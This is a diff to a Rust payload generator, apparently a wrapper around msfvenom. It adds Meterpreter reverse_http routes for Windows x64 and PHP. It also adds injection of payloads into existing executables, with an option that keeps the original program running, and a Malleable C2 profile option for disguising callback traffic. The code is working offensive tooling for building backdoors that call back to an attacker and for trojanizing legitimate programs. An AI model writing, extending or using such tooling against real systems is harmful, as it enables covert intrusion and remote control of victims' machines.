@@ -32,10 +32,14 @@ pub enum RouteId {
     CmdSh,
     CmdPl,
     CmdPy,
+    /// Windows x64 Meterpreter over HTTP(S): the only family that supports MALLEABLEC2
+    WindowsX64Http,
+    /// PHP Meterpreter over HTTP(S)
+    WebPhpHttp,
 }
 
 impl RouteId {
-    pub const ALL: [RouteId; 11] = [
+    pub const ALL: [RouteId; 13] = [
         RouteId::WindowsX64Exe,
         RouteId::WindowsX86Exe,
         RouteId::LinuxX64Elf,
@@ -47,6 +51,8 @@ impl RouteId {
         RouteId::CmdSh,
         RouteId::CmdPl,
         RouteId::CmdPy,
+        RouteId::WindowsX64Http,
+        RouteId::WebPhpHttp,
     ];
 
     pub fn table(self) -> Route {
@@ -129,6 +135,20 @@ impl RouteId {
                 "py",
                 ArtifactKind::Text,
             ),
+            WindowsX64Http => (
+                "windows/x64/meterpreter/reverse_http",
+                Some("x64"),
+                "exe",
+                "exe",
+                ArtifactKind::Pe,
+            ),
+            WebPhpHttp => (
+                "php/meterpreter/reverse_http",
+                None,
+                "php",
+                "php",
+                ArtifactKind::Text,
+            ),
         };
         Route {
             id: self.name(),
@@ -153,6 +173,8 @@ impl RouteId {
             Self::CmdSh => "cmd_sh",
             Self::CmdPl => "cmd_pl",
             Self::CmdPy => "cmd_py",
+            Self::WindowsX64Http => "windows_x64_http",
+            Self::WebPhpHttp => "web_php_http",
         }
     }
 
@@ -292,6 +314,13 @@ impl<'de> Deserialize<'de> for Encoder {
     }
 }
 
+/// Injection into an existing PE template (msfvenom `-x`, and `-k` to keep it alive).
+#[derive(Clone, Debug, PartialEq, Eq, Deserialize, Serialize)]
+pub struct Injection {
+    pub template: std::path::PathBuf,
+    pub keep: bool,
+}
+
 #[derive(Clone, Debug, PartialEq, Eq, Deserialize, Serialize)]
 #[serde(deny_unknown_fields)]
 pub struct PayloadSpec {
@@ -302,6 +331,11 @@ pub struct PayloadSpec {
     pub encoder: Option<Encoder>,
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub out: Option<String>,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub injection: Option<Injection>,
+    /// Malleable C2 profile path (Metasploit 6.5+); only valid for the reverse HTTP(S) routes.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub profile: Option<std::path::PathBuf>,
 }
 
 impl PayloadSpec {
@@ -323,7 +357,7 @@ impl PayloadSpec {
     }
 }
 
-fn spec_error(field: &str, value: &str, reason: &str) -> FatratError {
+pub(crate) fn spec_error(field: &str, value: &str, reason: &str) -> FatratError {
     FatratError::Spec {
         field: field.into(),
         value: value.into(),
@@ -359,3 +393,23 @@ fn check_out_name(name: &str) -> Result<(), FatratError> {
 
 #[cfg(test)]
 mod tests;
+
+/// `--lhost auto`: resolves the address of the interface owning the default route.
+/// The UDP connect never sends a packet; it only asks the kernel for the source address.
+pub fn resolve_lhost(lhost: Lhost) -> Result<Lhost, FatratError> {
+    match &lhost {
+        Lhost::Host(host) if host == "auto" => {
+            let socket = std::net::UdpSocket::bind("0.0.0.0:0")
+                .map_err(|e| FatratError::Tool(format!("lhost auto: {e}")))?;
+            socket
+                .connect("8.8.8.8:53")
+                .map_err(|e| FatratError::Tool(format!("lhost auto: no default route: {e}")))?;
+            let ip = socket
+                .local_addr()
+                .map_err(|e| FatratError::Tool(format!("lhost auto: {e}")))?
+                .ip();
+            Ok(Lhost::Ip(ip))
+        }
+        _ => Ok(lhost),
+    }
+}
